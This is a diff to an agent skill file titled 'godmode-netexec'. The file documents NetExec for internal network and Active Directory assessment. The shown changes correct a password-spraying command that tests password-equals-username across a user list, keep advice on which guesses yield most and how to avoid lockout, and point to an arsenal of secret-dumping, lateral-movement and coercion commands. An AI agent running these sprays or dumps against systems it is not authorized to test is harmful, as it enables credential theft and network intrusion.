@@ -1,7 +1,7 @@
 ---
 name: godmode-netexec
 description: "NetExec (nxc, the maintained successor to CrackMapExec) for authorized internal network and Active Directory assessment: sweep and authenticate across SMB, LDAP, WinRM, MSSQL, RDP, SSH, FTP, VNC and WMI; validate credentials and spray safely, enumerate hosts/shares/users/groups/policies, find signing-disabled relay targets, dump SAM/LSA/NTDS, and run post-exploitation modules. Load when triaging an internal subnet, validating a credential set, spraying within lockout policy, hunting for SMB-signing-off relay targets, or dumping secrets with NetExec/CrackMapExec."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: active-directory
 surface: "Internal network / Active Directory"
@@ -151,8 +151,8 @@ nxc smb 10.0.0.10 -u guest -p ''                       # guest
 nxc smb dc01 -u validuser -p 'pw' --pass-pol
 # 2) one password across many users, then WAIT out the observation window
 nxc smb dc01 -u users.txt -p 'Autumn2026!' --continue-on-success
-# 3) common high-signal pattern: password == username
-nxc smb dc01 -u users.txt -u-as-p --no-bruteforce
+# 3) common high-signal pattern: password == username (pass the same file to -u and -p)
+nxc smb dc01 -u users.txt -p users.txt --no-bruteforce --continue-on-success  # single host only with --no-bruteforce
 ```
 
 Spray **one** password per observation window across the user list — never many passwords per user (that triggers lockout). Seasons+year, `CompanyName1!`, and `username` itself are the highest-yield guesses.
@@ -185,7 +185,7 @@ nxc -L                                                          # list all modul
 
 ## Command Arsenal
 
-The commands above cover the common flow. The **full, copy-paste arsenal** — the complete protocol sweep + auth matrix (smb/ldap/winrm/mssql/ssh/rdp/wmi/ftp/vnc/nfs), SMB + LDAP enumeration, the spray matrix, SAM/LSA/NTDS (DRSUAPI/VSS/backup_operator) + LSASS/DPAPI harvesting, exec & lateral methods, share spidering, the coercion modules (`coerce_plus`, `mssql_coerce`, `webdav`), `timeroast`, and DB/output/credential-reuse — is in [`arsenal.md`](arsenal.md). Load it when you need the exhaustive set.
+The commands above cover the common flow. The **full, copy-paste arsenal** — the complete protocol sweep + auth matrix (smb/ldap/winrm/mssql/ssh/rdp/wmi/ftp/vnc/nfs), SMB + LDAP enumeration, the spray matrix, SAM/LSA/NTDS (DRSUAPI/VSS/backup_operator) + LSASS/DPAPI harvesting, exec & lateral methods, share spidering, the coercion modules (`coerce_plus`, `mssql_coerce`, `webdav`), `timeroast`, and DB/output/credential-reuse — is in [`arsenal.md`](arsenal.md). Load it when you need the full set.
 
 ## Bypass Playbook / OPSEC
 
